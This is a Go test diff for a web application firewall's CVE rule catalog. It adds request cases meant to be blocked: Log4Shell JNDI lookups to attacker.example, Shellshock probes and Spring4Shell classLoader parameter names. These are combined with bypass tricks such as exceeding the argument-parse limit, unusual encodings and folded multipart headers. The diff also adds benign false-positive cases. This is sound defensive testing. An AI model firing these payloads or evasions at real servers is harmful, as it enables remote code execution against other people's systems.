@@ -171,6 +171,11 @@ var catalogCases = map[string]cveCases{
 				headers: map[string]string{"Content-Type": "Application/X-WWW-Form-Urlencoded"},
 				body:    "user=%24%7Bjndi:ldap://attacker.example/a%7D"},
 			{name: "html entities in a header", uri: "/", headers: map[string]string{"X-A": "&#36;&#123;jndi:ldap://attacker.example/a}"}},
+			// #4131: past the engine's argument limit; the rule also reads the
+			// request line and the raw body.
+			{name: "query past the argument limit", uri: "/?" + filler + "q=" + url.QueryEscape("${jndi:ldap://attacker.example/a}")},
+			{name: "form past the argument limit", method: "POST", uri: "/login", headers: formType,
+				body: filler + "user=" + url.QueryEscape("${jndi:ldap://attacker.example/a}")},
 		},
 		blockedOnPurpose: []request{
 			// A lookup nested in another is how the obfuscated forms spell
@@ -190,6 +195,10 @@ var catalogCases = map[string]cveCases{
 		},
 	},
 }
+
+// filler is 1000 ordinary parameters: what the engine parses into ARGS before
+// it stops (its default argument limit), while the server reads on.
+var filler = strings.Repeat("a=1&", 1000)
 
 // formType is the header of a URL-encoded form body.
 var formType = map[string]string{"Content-Type": "application/x-www-form-urlencoded"}
@@ -242,12 +251,32 @@ func init() {
 			{name: "xml attribute with entities", method: "POST", uri: "/cgi-bin/api",
 				headers: map[string]string{"Content-Type": "application/xml"}, body: `<a x="&#40;&#41; { :;}; id"/>`},
 			{name: "leading blanks in a header", uri: "/cgi-bin/status", headers: map[string]string{"User-Agent": "   " + shellshock}},
+			// #4131: past the engine's limit of parsed arguments, and split on
+			// ";" as the classic CGI libraries do.
+			{name: "query parameter past the argument limit", uri: "/cgi-bin/status?" + filler + "x=" + url.QueryEscape(shellshock)},
+			{name: "parameter name past the argument limit", uri: "/cgi-bin/status?" + filler + url.QueryEscape(shellshock) + "=1"},
+			{name: "form field past the argument limit", method: "POST", uri: "/cgi-bin/form", headers: formType,
+				body: filler + "x=" + url.QueryEscape(shellshock)},
+			{name: "semicolon-separated query parameter", uri: "/cgi-bin/status?a=1;x=" + url.QueryEscape(shellshock)},
+			{name: "cookie past many cookies", uri: "/cgi-bin/status",
+				headers: map[string]string{"Cookie": strings.Repeat("c=1; ", 1100) + "x=" + shellshock}},
+			{name: "UTF-16 text body with a byte order mark", method: "POST", uri: "/cgi-bin/api",
+				headers: map[string]string{"Content-Type": "text/plain; charset=utf-16"}, body: encodeUTF(shellshock, 2, false, true)},
+			{name: "UTF-8 text body with a byte order mark", method: "POST", uri: "/cgi-bin/api",
+				headers: map[string]string{"Content-Type": "text/plain"}, body: "\xef\xbb\xbf" + shellshock},
 		},
 		blockedOnPurpose: []request{
 			// A value that is only an anonymous function definition runs
 			// nothing, but it is refused like the probe it starts as.
 			{name: "anonymous function in a json value", method: "POST", uri: "/api", headers: jsonType,
 				body: `{"snippet":"() { echo hi; }"}`},
+			// In a body, a value also starts at each line: a multipart or text
+			// value is a line, so a later line of a form value is refused too.
+			{name: "later line of a form value", method: "POST", uri: "/api", headers: formType,
+				body: "x=" + url.QueryEscape("hello\n() { :; }")},
+			// Source code with an anonymous function that starts a line.
+			{name: "unindented Dart closure on its own line", method: "POST", uri: "/scripts",
+				headers: map[string]string{"Content-Type": "text/plain"}, body: "list.forEach(\n() {\n  print(1);\n});\n"},
 		},
 		benign: []request{
 			{name: "browser user agent", uri: "/", headers: map[string]string{
@@ -270,6 +299,19 @@ func init() {
 			{name: "code block in markdown", method: "POST", uri: "/api", headers: jsonType,
 				body: `{"md":"Call it like this:` + bs + `n` + bs + `n    foo() { bar; }` + bs + `n"}`},
 			{name: "ordinary cookies", uri: "/", headers: map[string]string{"Cookie": "a=1; b=(x); _ga=GA1.2.3"}},
+			// #4131 review: source code that the body rule refused.
+			{name: "javascript method with a quoted key", method: "POST", uri: "/scripts",
+				headers: map[string]string{"Content-Type": "application/javascript"},
+				body:    `export default{watch:{"form.name"(){return 1},'a-b'(v){}}};`},
+			{name: "javascript method with a quoted key in a json string", method: "POST", uri: "/api", headers: jsonType,
+				body: `{"code":"watch:{` + bs + `"form.name` + bs + `"(){return 1}}"}`},
+			{name: "dart closures", method: "POST", uri: "/scripts",
+				headers: map[string]string{"Content-Type": "text/plain"},
+				body:    "final f = () {\n  return 1;\n};\nlist.forEach(\n  () {\n    print(1);\n  },\n);\n"},
+			{name: "dart closure in a json string", method: "POST", uri: "/api", headers: jsonType,
+				body: `{"code":"final f = () { return 1; };"}`},
+			{name: "later line of a query value", uri: "/?x=" + url.QueryEscape("hello\n() { :; }")},
+			{name: "many ordinary parameters", uri: "/?" + filler + "q=" + url.QueryEscape("() => {}")},
 		},
 	}
 
@@ -306,6 +348,8 @@ func init() {
 				body: strings.Replace(multipart(`NAME="CLASS.MODULE.CLASSLOADER.x"`, "x"), "Content-Disposition", "CONTENT-DISPOSITION", 1)},
 			{name: "multipart without a boundary", method: "POST", uri: "/app/upload",
 				headers: map[string]string{"Content-Type": "multipart/form-data"}, body: multipart(`name="`+springPattern+`"`, "x")},
+			{name: "multipart Q-encoded name with hex escapes", method: "POST", uri: "/app/upload", headers: multipartType,
+				body: multipart(`name="=?UTF-8?Q?=63lass=2Emodule.classLoader.x?="`, "x")},
 			{name: "multipart Q-encoded name", method: "POST", uri: "/app/upload", headers: multipartType,
 				body: multipart(`name="=?UTF-8?Q?`+springPattern+`?="`, "x")},
 			{name: "multipart blanks around the name", method: "POST", uri: "/app/upload", headers: multipartType,
@@ -313,6 +357,25 @@ func init() {
 			{name: "UTF-16 form body", method: "POST", uri: "/app/greeting",
 				headers: map[string]string{"Content-Type": "application/x-www-form-urlencoded; charset=UTF-16LE"},
 				body:    encodeUTF(springPattern+"=x", 2, false, false)},
+			// #4131: past the engine's limit of parsed arguments.
+			{name: "query past the argument limit", uri: "/app/greeting?" + filler + springPattern + "=x"},
+			{name: "url-encoded name past the argument limit", uri: "/app/greeting?" + filler + "%63lass%2Emodule.classLoader.x=1"},
+			{name: "form past the argument limit", method: "POST", uri: "/app/greeting", headers: formType,
+				body: filler + "_" + springPattern + "=x"},
+			{name: "form past the argument limit, upper-case content type", method: "POST", uri: "/app/greeting",
+				headers: map[string]string{"Content-Type": "APPLICATION/X-WWW-FORM-URLENCODED"}, body: filler + springPattern + "=x"},
+			// #4131: the name on a folded header line, or after a parameter
+			// holding a percent-encoded line break the server never decodes.
+			{name: "multipart name on a folded line", method: "POST", uri: "/app/upload", headers: multipartType,
+				body: multipart("\n\tname=\""+springPattern+"\"", "x")},
+			{name: "multipart name after an encoded line break", method: "POST", uri: "/app/upload", headers: multipartType,
+				body: multipart(`filename="a%0d%0a.txt"; name="`+springPattern+`"`, "x")},
+			{name: "multipart RFC 2231 name after an encoded line break", method: "POST", uri: "/app/upload", headers: multipartType,
+				body: multipart(`filename="a%0a.txt"; name*=UTF-8''%63lass.module.classLoader.x`, "x")},
+			{name: "upper-case multipart content type", method: "POST", uri: "/app/upload",
+				headers: map[string]string{"Content-Type": "Multipart/Form-Data; boundary=XX"}, body: multipart(`name="`+springPattern+`"`, "x")},
+			{name: "mixed multipart content type", method: "POST", uri: "/app/upload",
+				headers: map[string]string{"Content-Type": "multipart/mixed; boundary=XX"}, body: multipart(`name="`+springPattern+`"`, "x")},
 		},
 		blockedOnPurpose: []request{
 			// Spring only ever resolves a "class" property to getClass(), so a
@@ -337,6 +400,17 @@ func init() {
 			{name: "html form upload", method: "POST", uri: "/app/upload", headers: multipartType,
 				body: multipart(`name="f"; filename="a.html"`, `<input name="user.class.x">`)},
 			{name: "form-like body without a content type, which the server does not parse", method: "POST", uri: "/app/greeting", body: springPattern + "=x"},
+			// #4131: only a multipart request has part headers; the server does
+			// not parse any other body as multipart.
+			{name: "text body quoting a part header", method: "POST", uri: "/notes",
+				headers: map[string]string{"Content-Type": "text/plain"}, body: `Content-Disposition: form-data; name="` + springPattern + `"`},
+			{name: "multipart body sent as text, which the server does not parse", method: "POST", uri: "/app/upload",
+				headers: map[string]string{"Content-Type": "text/plain"}, body: multipart(`name="`+springPattern+`"`, "x")},
+			{name: "multipart body without a content type, which the server does not parse", method: "POST", uri: "/app/upload",
+				body: multipart(`name="`+springPattern+`"`, "x")},
+			{name: "json body quoting a form", method: "POST", uri: "/api", headers: jsonType,
+				body: `{"raw":"a=1&` + springPattern + `=x"}`},
+			{name: "many ordinary parameters", uri: "/app/greeting?" + filler + "class=premium&user.name=a"},
 		},
 	}
 
